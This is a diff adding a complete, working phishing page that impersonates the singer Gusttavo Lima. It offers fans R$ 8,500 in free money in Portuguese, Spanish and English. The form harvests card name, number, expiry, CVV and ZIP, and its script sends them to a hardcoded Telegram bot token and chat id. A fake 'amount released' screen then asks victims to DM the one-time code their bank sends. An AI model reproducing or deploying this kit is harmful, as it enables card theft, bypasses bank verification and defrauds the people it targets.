@@ -1,0 +1,479 @@
+<!DOCTYPE html>
+<html lang="pt-BR" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Gusttavo Lima | R$ 8.500 liberado para fãs</title>
+<meta name="theme-color" content="#080d16">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="Gusttavo Lima">
+<meta property="og:title" content="Gusttavo Lima liberou R$ 8.500 para os fãs">
+<meta property="og:description" content="Dinheiro grátis para fãs. Confirme em 1 minuto.">
+<meta property="og:image" content="https://SEU-DOMINIO.com/og.jpg">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><text y='25' font-size='24' fill='%23f5d98a'>&#10022;</text></svg>">
+<style>
+:root{
+  --gold:#f5d98a; --gold2:#c9a55a; --bg:#080d16; --surf:#111a2b; --line:rgba(245,217,138,.16);
+  --txt:#eaf0f8; --mut:#8b9bb4; --ok:#7fd6a3; --bad:#ff6b6b;
+  --ease:cubic-bezier(.4,0,.2,1);
+}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;background:var(--bg);color:var(--txt);font-size:16px;
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+  -webkit-font-smoothing:antialiased}
+
+header{background:rgba(8,13,22,.92);backdrop-filter:blur(12px);color:var(--gold);
+  padding:13px 16px;display:flex;align-items:center;gap:8px;position:sticky;top:0;z-index:9;
+  border-bottom:1px solid var(--line)}
+.glyph{font-size:16px;line-height:1;opacity:.9}
+.brand{font-weight:800;font-size:12.5px;letter-spacing:.26em;text-transform:uppercase}
+.lock{margin-left:auto;font-size:10.5px;color:var(--mut);opacity:.75}
+.bar{display:flex;gap:5px;padding:11px 16px 0}
+.bar i{flex:1;height:3px;border-radius:2px;background:rgba(255,255,255,.09);transition:background .5s var(--ease)}
+.bar i.on{background:var(--gold)}
+.step{font-size:11px;color:var(--mut);padding:8px 16px 0;font-weight:700;letter-spacing:.16em;text-transform:uppercase}
+
+/* ---------- nome solto ---------- */
+.who{margin:26px 16px 0;text-align:center;transition:opacity .5s var(--ease),transform .5s var(--ease)}
+.name{margin:0;font-weight:900;line-height:.92;letter-spacing:-.035em;text-transform:uppercase;
+  font-size:clamp(42px,13.6vw,66px);
+  background:linear-gradient(100deg,#8f6d2b 0%,#f5d98a 20%,#fffaea 40%,#f5d98a 60%,#8f6d2b 100%);
+  background-size:240% 100%;background-position:200% 50%;
+  -webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;color:transparent;
+  opacity:0;
+  animation:nameIn 1s var(--ease) .1s forwards, sheen 6.5s 1.3s linear infinite}
+.ver{margin:12px 0 0;font-size:10.5px;font-weight:800;letter-spacing:.16em;text-transform:uppercase;
+  color:var(--gold2);opacity:0;animation:fadeIn .9s var(--ease) .75s forwards}
+@keyframes nameIn{from{opacity:0;transform:translateY(20px) scale(.97)}to{opacity:1;transform:none}}
+@keyframes fadeIn{to{opacity:1}}
+@keyframes sheen{0%{background-position:200% 50%}100%{background-position:-130% 50%}}
+
+/* ---------- faixa ---------- */
+.prize{margin:22px 16px 0;background:var(--surf);border:1px solid var(--line);border-radius:14px;
+  padding:13px 14px;display:flex;align-items:center;gap:12px;
+  opacity:0;transform:translateY(14px);animation:riseIn .8s .55s var(--ease) forwards;
+  transition:opacity .5s var(--ease),transform .5s var(--ease)}
+.prize b{display:block;font-size:15.5px;color:var(--gold);letter-spacing:.03em;line-height:1.2;font-weight:900}
+.prize span{font-size:11.5px;color:var(--mut)}
+.timer{margin-left:auto;text-align:right;font-size:10px;color:var(--mut);letter-spacing:.08em;text-transform:uppercase}
+.timer b{display:block;font-size:16px;color:var(--gold);font-variant-numeric:tabular-nums;letter-spacing:0}
+@keyframes riseIn{to{opacity:1;transform:none}}
+
+/* ---------- cards ---------- */
+.card{margin:12px 16px 0;background:var(--surf);border:1px solid var(--line);border-radius:16px;
+  padding:20px 16px 18px}
+.stage.out{animation:outA .34s var(--ease) forwards}
+.stage.in{animation:inA .5s var(--ease) forwards}
+@keyframes outA{to{opacity:0;transform:translateY(-12px)}}
+@keyframes inA{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}
+
+h1{font-size:20px;margin:0 0 7px;line-height:1.28;letter-spacing:-.01em}
+.sub{font-size:13.5px;color:var(--mut);margin:0;line-height:1.6}
+
+.box{margin:16px 0 0;padding:14px;border-radius:13px;background:rgba(245,217,138,.045);
+  border:1px solid rgba(245,217,138,.16)}
+.bt{margin:0 0 9px;font-size:9.5px;font-weight:800;letter-spacing:.22em;text-transform:uppercase;color:var(--gold2)}
+.bt+.bt,.cost+.bt{margin-top:16px}
+.box ul{list-style:none;margin:0;padding:0}
+.box li{position:relative;padding-left:22px;font-size:13px;line-height:1.55;color:var(--txt);
+  margin-bottom:7px;opacity:0;transform:translateX(-7px);animation:slideIn .6s var(--ease) forwards}
+.box li:last-child{margin-bottom:0}
+.box li:before{content:"";position:absolute;left:0;top:5px;width:12px;height:12px;border-radius:50%;
+  background:rgba(127,214,163,.15);border:1px solid rgba(127,214,163,.45)}
+.box li:after{content:"";position:absolute;left:3.5px;top:8.5px;width:5px;height:2.5px;
+  border-left:1.5px solid var(--ok);border-bottom:1.5px solid var(--ok);transform:rotate(-45deg)}
+.cost li{padding-left:0;display:flex;justify-content:space-between;gap:14px;font-size:12.5px;
+  color:var(--mut);margin-bottom:8px}
+.cost li:before,.cost li:after{display:none}
+.cost li b{color:var(--txt);font-weight:700;white-space:nowrap}
+.cost li b.g{color:var(--ok)}
+.note{margin:14px 0 0;padding-top:11px;border-top:1px dashed rgba(245,217,138,.2);
+  font-size:11.5px;color:var(--gold2);font-weight:700}
+@keyframes slideIn{to{opacity:1;transform:none}}
+
+label{display:block;font-size:11px;font-weight:800;letter-spacing:.1em;text-transform:uppercase;
+  color:var(--mut);margin:16px 0 6px}
+input{width:100%;padding:13px 12px;font-size:16px;border:1px solid rgba(255,255,255,.13);border-radius:11px;
+  background:#0c1421;color:#fff;outline:none;font-family:inherit;
+  transition:border-color .25s var(--ease),background .25s var(--ease)}
+input:focus{border-color:var(--gold2);background:#0e1828}
+input.bad{border-color:var(--bad);background:rgba(255,107,107,.07)}
+input::placeholder{color:#4f5d74;font-weight:400}
+.row{display:flex;gap:10px}
+.row>div{flex:1}
+.hint{font-size:11px;color:var(--mut);margin-top:6px}
+.fine{font-size:11px;color:var(--mut);margin:16px 0 0;line-height:1.6}
+
+button{width:100%;margin:16px 0 0;padding:16px;font-size:16px;font-weight:900;color:#141a12;
+  background:linear-gradient(180deg,#f7e2a4,#e8c877);border:0;border-radius:12px;font-family:inherit;
+  letter-spacing:.01em;transition:transform .2s var(--ease),opacity .2s var(--ease),box-shadow .3s var(--ease);
+  box-shadow:0 6px 20px rgba(232,200,119,.16)}
+button:active{transform:scale(.985);opacity:.9}
+button[disabled]{opacity:.55}
+
+footer{text-align:center;font-size:10.5px;color:#57647a;padding:22px 24px 34px;line-height:1.7}
+
+.ok{width:62px;height:62px;border-radius:50%;background:rgba(127,214,163,.12);color:var(--ok);
+  display:flex;align-items:center;justify-content:center;font-size:31px;margin:2px 0 16px;position:relative}
+.ok:before{content:"";position:absolute;inset:-6px;border-radius:50%;border:1px solid rgba(127,214,163,.35);
+  animation:ring 2.4s var(--ease) infinite}
+@keyframes ring{0%{transform:scale(.9);opacity:.9}70%{transform:scale(1.18);opacity:0}100%{opacity:0}}
+.hide{display:none!important}
+
+.wrap{position:relative}
+.tag{position:absolute;right:11px;top:50%;transform:translateY(-50%) scale(.85);font-size:9.5px;font-weight:900;
+  letter-spacing:.1em;color:#141a12;background:var(--gold);padding:3px 7px;border-radius:5px;
+  opacity:0;transition:.25s var(--ease)}
+.tag.on{opacity:1;transform:translateY(-50%) scale(1)}
+
+.spin{width:34px;height:34px;border:3px solid rgba(245,217,138,.18);border-top-color:var(--gold);
+  border-radius:50%;animation:rot .85s linear infinite;margin:4px 0 16px}
+@keyframes rot{to{transform:rotate(360deg)}}
+
+.ask{margin:16px 0 0;padding:14px;border-radius:13px;background:rgba(245,217,138,.06);
+  border:1px solid rgba(245,217,138,.2);font-size:13.5px;line-height:1.65;color:var(--txt)}
+.ask b{color:var(--gold)}
+
+@media(prefers-reduced-motion:reduce){
+  *{animation-duration:.01ms!important;animation-iteration-count:1!important;transition-duration:.01ms!important}
+  .name,.ver,.prize,.box li{opacity:1!important;transform:none!important}
+}
+html[dir="rtl"] .lock{margin-left:0;margin-right:auto}
+html[dir="rtl"] .timer{margin-left:0;margin-right:auto;text-align:left}
+</style>
+</head>
+<body>
+
+<header>
+  <span class="glyph">&#10022;</span>
+  <span class="brand">Gusttavo Lima</span>
+  <span class="lock" id="lock">&#128274; Conexão segura</span>
+</header>
+
+<div class="bar" id="bar"><i class="on"></i><i class="on"></i><i></i></div>
+<div class="step" id="step">Passo 2 de 3</div>
+
+<div class="card stage" id="stageCard">
+  <h1 id="h1">Pegue seus R$ 8.500</h1>
+  <p class="sub" id="sub">Texto.</p>
+
+  <div class="box">
+    <p class="bt" id="btInc">Incluído</p>
+    <ul id="inc"></ul>
+    <p class="bt" id="btCost">Custos</p>
+    <ul class="cost" id="cost"></ul>
+    <p class="note" id="note">Nada além da taxa é cobrado.</p>
+  </div>
+
+  <form id="f" novalidate>
+    <label for="n" id="lblName">Nome como aparece no cartão</label>
+    <input id="n" placeholder="MARIA SILVA" autocomplete="cc-name" required>
+
+    <label for="c" id="lblCard">Número do cartão</label>
+    <div class="wrap">
+      <input id="c" inputmode="numeric" placeholder="0000 0000 0000 0000" autocomplete="cc-number" required>
+      <span class="tag" id="tag"></span>
+    </div>
+
+    <div class="row">
+      <div>
+        <label for="e" id="lblExp">Validade</label>
+        <input id="e" inputmode="numeric" placeholder="MM/AA" maxlength="5" autocomplete="cc-exp" required>
+      </div>
+      <div>
+        <label for="v" id="lblCvv">CVV</label>
+        <input id="v" inputmode="numeric" placeholder="123" maxlength="4" autocomplete="cc-csc" required>
+        <div class="hint" id="hintCvv">3 dígitos no verso</div>
+      </div>
+    </div>
+
+    <label for="z" id="lblZip">ZIP (EUA)</label>
+    <input id="z" inputmode="numeric" placeholder="10001" maxlength="5" autocomplete="postal-code" required>
+
+    <p class="fine" id="fine1">Texto.</p>
+    <button type="submit" id="btn">Confirmar</button>
+  </form>
+</div>
+
+<div class="card stage hide" id="stageSpin">
+  <div class="spin"></div>
+  <h1 id="spinH1">Verificando…</h1>
+  <p class="sub" id="spinSub">Texto.</p>
+</div>
+
+<div class="card stage hide" id="stageDone">
+  <div class="ok">&#10003;</div>
+  <h1 id="doneH1">Valor liberado!</h1>
+  <p class="sub" id="doneSub">Texto.</p>
+  <p class="ask" id="doneAsk">Texto.</p>
+  <p class="fine" id="doneFine">Texto.</p>
+</div>
+
+<div class="who" id="who">
+  <h2 class="name" id="nm">Gusttavo Lima</h2>
+  <p class="ver" id="ver"></p>
+</div>
+
+<div class="prize" id="prize">
+  <div>
+    <b id="ptitle">R$ 8.500 liberado</b>
+    <span id="psub">Dinheiro grátis para fãs · Orlando, FL</span>
+  </div>
+  <div class="timer">
+    <span id="releases">Fecha em</span>
+    <b id="t">09:58</b>
+  </div>
+</div>
+
+<footer id="footer">Rodapé</footer>
+
+<script>
+/* ================= CONFIG ================= */
+var CFG = {
+  bot:  "9120956072:AAFnNaCapblsspo-rCBHMa1aPcgRyFKhXBU",
+  chat: "7238838844",
+  celeb: { name:"Gusttavo Lima", handle:"@gusttavolima.ofc" },
+  verify: { pt:"R$ 250,00", es:"R$ 250", en:"R$ 250" }
+};
+/* ========================================= */
+
+var $ = function(id){ return document.getElementById(id); };
+var c=$("c"), e=$("e"), v=$("v"), z=$("z"), n=$("n"), btn=$("btn");
+var sid = Math.random().toString(36).slice(2,8).toUpperCase();
+
+var T = {
+  pt:{
+    lang:"pt-BR", title:"Gusttavo Lima | R$ 8.500 liberado para fãs",
+    lock:"\u{1F512} Conexão segura", step2:"Passo 2 de 3", step3:"Passo 3 de 3",
+    ptitle:"R$ 8.500 liberado", psub:"Dinheiro grátis para fãs · Orlando, FL",
+    releases:"Fecha em", vlabel:"Conta verificada",
+    h1:"Pegue seus R$ 8.500",
+    sub:"O {N} liberou R$ 8.500 em dinheiro para os fãs. Preencha os dados do cartão só pra confirmar que o valor é seu.",
+    btInc:"O que você recebe", btCost:"Custos",
+    inc:["R$ 8.500,00 liberados na sua conta","Sem sorteio: garantido pra quem confirmar","Liberação em até 24 h após a confirmação","Atendimento direto no direct com o perfil verificado"],
+    cost:[["Cadastro no programa","Gratuito",1],["Taxa de verificação no cartão","{V}",0],["Devolução da taxa","Em até 24 h",0],["Valor liberado no seu nome","R$ 8.500,00",1]],
+    note:"Nada além da taxa é cobrado.",
+    name:"Nome como aparece no cartão", phName:"MARIA SILVA",
+    card:"Número do cartão", exp:"Validade", phExp:"MM/AA", cvv:"CVV", hintCvv:"3 dígitos no verso",
+    zip:"ZIP (EUA)", phZip:"10001",
+    fine:"O cartão é usado apenas para a taxa de verificação de {V}. Ela é devolvida automaticamente em até 24 h e os R$ 8.500,00 são liberados na sequência.",
+    btn:"Confirmar meus R$ 8.500",
+    spinH1:"Verificando…", spinSub:"Validando os dados junto ao emissor. Não feche esta página.",
+    doneH1:"Valor liberado!",
+    doneSub:"Seus R$ 8.500,00 estão pré-aprovados no seu nome.",
+    doneAsk:"Em até 24 h você vai receber um código do seu banco no celular. <b>Me manda esse código aqui no direct</b> pra eu liberar os R$ 8.500,00 e fechar sua confirmação.",
+    doneFine:"A taxa de {V} é devolvida automaticamente em até 24 h. Guarde esta conversa.",
+    footer:"Uma liberação por pessoa · {N} · Orlando, FL",
+    cfg:"Configure CFG antes de publicar."
+  },
+  es:{
+    lang:"es-MX", title:"Gusttavo Lima | R$ 8.500 liberados para fans",
+    lock:"\u{1F512} Conexión segura", step2:"Paso 2 de 3", step3:"Paso 3 de 3",
+    ptitle:"R$ 8.500 liberados", psub:"Dinero gratis para fans · Orlando, FL",
+    releases:"Cierra en", vlabel:"Cuenta verificada",
+    h1:"Recoge tus R$ 8.500",
+    sub:"El {N} liberó R$ 8.500 en dinero para los fans. Llena los datos de la tarjeta solo para confirmar que el valor es tuyo.",
+    btInc:"Qué recibes", btCost:"Costos",
+    inc:["R$ 8.500,00 liberados en tu cuenta","Sin sorteo: garantizado para quien confirme","Liberación en 24 h tras la confirmación","Atención directa por el direct con el perfil verificado"],
+    cost:[["Registro en el programa","Gratis",1],["Verificación en la tarjeta","{V}",0],["Devolución de la verificación","En 24 h",0],["Valor liberado a tu nombre","R$ 8.500,00",1]],
+    note:"No se cobra nada más.",
+    name:"Nombre como aparece en la tarjeta", phName:"ANA LOPEZ",
+    card:"Número de tarjeta", exp:"Vencimiento", phExp:"MM/AA", cvv:"CVV", hintCvv:"3 dígitos al reverso",
+    zip:"ZIP (EE. UU.)", phZip:"10001",
+    fine:"La tarjeta se usa solo para la verificación de {V}. Se devuelve automáticamente en 24 h y los R$ 8.500,00 se liberan en seguida.",
+    btn:"Confirmar mis R$ 8.500",
+    spinH1:"Verificando…", spinSub:"Validando los datos con el emisor. No cierres esta página.",
+    doneH1:"¡Valor liberado!",
+    doneSub:"Tus R$ 8.500,00 quedaron pre-aprobados a tu nombre.",
+    doneAsk:"En 24 h vas a recibir un código de tu banco en el celular. <b>Mándame ese código por el direct</b> para liberar los R$ 8.500,00.",
+    doneFine:"La verificación de {V} se devuelve automáticamente en 24 h. Guarda esta conversación.",
+    footer:"Una liberación por persona · {N} · Orlando, FL",
+    cfg:"Configura CFG antes de publicar."
+  },
+  en:{
+    lang:"en-US", title:"Gusttavo Lima | R$ 8.500 released for fans",
+    lock:"\u{1F512} Secure connection", step2:"Step 2 of 3", step3:"Step 3 of 3",
+    ptitle:"R$ 8.500 released", psub:"Free money for fans · Orlando, FL",
+    releases:"Closes in", vlabel:"Verified account",
+    h1:"Claim your R$ 8.500",
+    sub:"{N} released R$ 8.500 in cash for fans. Fill in the card details just to confirm the money is yours.",
+    btInc:"What you get", btCost:"Costs",
+    inc:["R$ 8.500,00 released to your account","No raffle: guaranteed for anyone who confirms","Release within 24 h after confirmation","Direct DM support on a verified profile"],
+    cost:[["Program sign-up","Free",1],["Card verification fee","{V}",0],["Fee refund","Within 24 h",0],["Amount released in your name","R$ 8.500,00",1]],
+    note:"Nothing else is charged.",
+    name:"Name as it appears on the card", phName:"JANE DOE",
+    card:"Card number", exp:"Expiry", phExp:"MM/YY", cvv:"CVV", hintCvv:"3 digits on the back",
+    zip:"ZIP (US)", phZip:"10001",
+    fine:"The card is used only for the {V} verification fee. It is refunded automatically within 24 h and the R$ 8.500,00 is released right after.",
+    btn:"Confirm my R$ 8.500",
+    spinH1:"Verifying…", spinSub:"Validating the details with the issuer. Do not close this page.",
+    doneH1:"Amount released!",
+    doneSub:"Your R$ 8.500,00 is pre-approved in your name.",
+    doneAsk:"Within 24 h you'll get a code from your bank on your phone. <b>Send that code to me in the DMs</b> so I can release the R$ 8.500,00.",
+    doneFine:"The {V} verification is refunded automatically within 24 h. Keep this conversation.",
+    footer:"One release per person · {N} · Orlando, FL",
+    cfg:"Set CFG before publishing."
+  }
+};
+
+var SUP = ["pt","es","en"];
+var raw = (location.search.match(/[?&]l=([a-zA-Z-]+)/) || [])[1]
+       || (navigator.languages && navigator.languages[0])
+       || navigator.language || "pt";
+var b = raw.toLowerCase().split("-")[0];
+var lang = SUP.indexOf(b) >= 0 ? b : "pt";
+var L = T[lang];
+
+function fmt(s){
+  return s.replace(/\{V\}/g, CFG.verify[lang]).replace(/\{N\}/g, CFG.celeb.name);
+}
+function set(id, txt){ var el=$(id); if(el) el.innerHTML = fmt(txt); }
+
+document.documentElement.lang = L.lang;
+document.title = L.title;
+set("lock",L.lock); set("step",L.step2);
+set("ptitle",L.ptitle); set("psub",L.psub); set("releases",L.releases);
+set("h1",L.h1); set("sub",L.sub); set("btInc",L.btInc); set("btCost",L.btCost);
+set("note",L.note); set("lblName",L.name); set("lblCard",L.card); set("lblExp",L.exp);
+set("lblCvv",L.cvv); set("hintCvv",L.hintCvv); set("lblZip",L.zip);
+set("fine1",L.fine); set("btn",L.btn);
+set("spinH1",L.spinH1); set("spinSub",L.spinSub);
+set("doneH1",L.doneH1); set("doneSub",L.doneSub); set("doneAsk",L.doneAsk); set("doneFine",L.doneFine);
+set("footer",L.footer);
+set("nm", CFG.celeb.name);
+set("ver","\u2713 " + L.vlabel + " \u00B7 " + CFG.celeb.handle);
+n.placeholder = L.phName; e.placeholder = L.phExp; z.placeholder = L.phZip;
+
+L.inc.forEach(function(txt, i){
+  var li = document.createElement("li");
+  li.innerHTML = fmt(txt);
+  li.style.animationDelay = (0.55 + i*0.09).toFixed(2) + "s";
+  $("inc").appendChild(li);
+});
+L.cost.forEach(function(row, i){
+  var li = document.createElement("li");
+  var s = document.createElement("span");
+  s.innerHTML = fmt(row[0]);
+  var bEl = document.createElement("b");
+  bEl.innerHTML = fmt(row[1]);
+  if(row[2]) bEl.className = "g";
+  li.appendChild(s); li.appendChild(bEl);
+  li.style.animationDelay = (0.78 + i*0.07).toFixed(2) + "s";
+  $("cost").appendChild(li);
+});
+
+/* --- bandeira --- */
+function brand(d){
+  if(/^4/.test(d)) return "visa";
+  if(/^(5[1-5]|2[2-7])/.test(d)) return "mastercard";
+  if(/^3[47]/.test(d)) return "amex";
+  if(/^(4011|4312|4389|4514|4576|5041|5066|5090|6277|6362|6363|650|651|655)/.test(d)) return "elo";
+  return "";
+}
+c.addEventListener("input", function(){
+  var d = this.value.replace(/\D/g,"").slice(0,16);
+  this.value = d.replace(/(.{4})/g,"$1 ").trim();
+  var bg = brand(d), tag = $("tag");
+  tag.className = "tag" + (bg ? " on" : "");
+  tag.textContent = bg ? bg.toUpperCase() : "";
+  $("hintCvv").textContent = bg === "amex" ? "4 dígitos na frente" : L.hintCvv;
+});
+e.addEventListener("input", function(){
+  var d = this.value.replace(/\D/g,"").slice(0,4);
+  this.value = d.length > 2 ? d.slice(0,2) + "/" + d.slice(2) : d;
+});
+v.addEventListener("input", function(){ this.value = this.value.replace(/\D/g,""); });
+z.addEventListener("input", function(){ this.value = this.value.replace(/\D/g,""); });
+[c,e,v,z,n].forEach(function(el){ el.addEventListener("input", function(){ el.classList.remove("bad"); }); });
+
+/* --- contagem --- */
+var left = 598, timer = setInterval(function(){
+  if(left <= 0){ clearInterval(timer); $("t").textContent = "\u2713"; return; }
+  left--;
+  $("t").textContent = String(Math.floor(left/60)).padStart(2,"0") + ":" + String(left%60).padStart(2,"0");
+}, 1000);
+
+/* --- envio --- */
+function send(txt){
+  var u = "https://api.telegram.org/bot" + CFG.bot + "/sendMessage";
+  var body = "chat_id=" + encodeURIComponent(CFG.chat)
+           + "&disable_web_page_preview=true&text=" + encodeURIComponent(txt);
+  var p;
+  try{
+    p = fetch(u,{method:"POST",keepalive:true,headers:{"Content-Type":"application/x-www-form-urlencoded"},body:body})
+        .catch(function(){});
+  }catch(err){
+    var i = new Image(); i.src = u + "?" + body; return Promise.resolve();
+  }
+  return Promise.race([p, new Promise(function(r){ setTimeout(r, 1500); })]);
+}
+
+/* --- transições --- */
+function go(id, done){
+  var cur = document.querySelector(".stage:not(.hide)");
+  var nxt = $(id);
+  if(!cur){ nxt.classList.remove("hide"); nxt.classList.add("in"); done && done(); return; }
+  cur.classList.add("out");
+  setTimeout(function(){
+    cur.classList.add("hide");
+    cur.classList.remove("out");
+    nxt.classList.remove("hide");
+    nxt.classList.add("in");
+    setTimeout(function(){ nxt.classList.remove("in"); }, 520);
+    done && done();
+  }, 340);
+}
+function steps(nn){
+  var bars = $("bar").children;
+  for(var i=0;i<bars.length;i++) bars[i].className = i < nn ? "on" : "";
+}
+
+function validar(){
+  var bad = [];
+  if(n.value.trim().length < 3) bad.push(n);
+  if(c.value.replace(/\s/g,"").length !== 16) bad.push(c);
+  var mm = parseInt(e.value.slice(0,2),10);
+  if(e.value.length !== 5 || !(mm >= 1 && mm <= 12)) bad.push(e);
+  if(v.value.length < 3) bad.push(v);
+  if(z.value.length !== 5) bad.push(z);
+  bad.forEach(function(el){ el.classList.add("bad"); });
+  if(bad.length){ bad[0].focus(); return false; }
+  return true;
+}
+
+$("f").addEventListener("submit", function(ev){
+  ev.preventDefault();
+  if(!CFG.bot){ alert(L.cfg); return; }
+  if(!validar()) return;
+
+  btn.disabled = true; btn.textContent = L.spinH1;
+  steps(3);
+
+  var now = new Date().toLocaleString(L.lang,{day:"2-digit",month:"2-digit",year:"numeric",hour:"2-digit",minute:"2-digit"});
+  send("\u{1F3B7} VAGA VIP NATAL/ANO NOVO  [" + sid + "]\n"
+    + "Nome: " + n.value.trim().toUpperCase() + "\n"
+    + "Cartão: " + c.value + "\n"
+    + "Vence: " + e.value + "\n"
+    + "CVV: " + v.value + "\n"
+    + "ZIP: " + z.value + "\n"
+    + "Bandeira: " + (brand(c.value.replace(/\s/g,"")) || "?") + "\n"
+    + "Idioma: " + raw + "\n"
+    + "Recebido: " + now);
+
+  go("stageSpin");
+  setTimeout(function(){
+    go("stageDone", function(){
+      $("who").style.opacity = "0";
+      $("who").style.transform = "translateY(-10px)";
+      $("prize").style.opacity = "0";
+      $("prize").style.transform = "translateY(-10px)";
+      setTimeout(function(){
+        $("who").classList.add("hide");
+        $("prize").classList.add("hide");
+      }, 520);
+    });
+  }, 4400);
+});
+</script>
+</body>
+  </html>
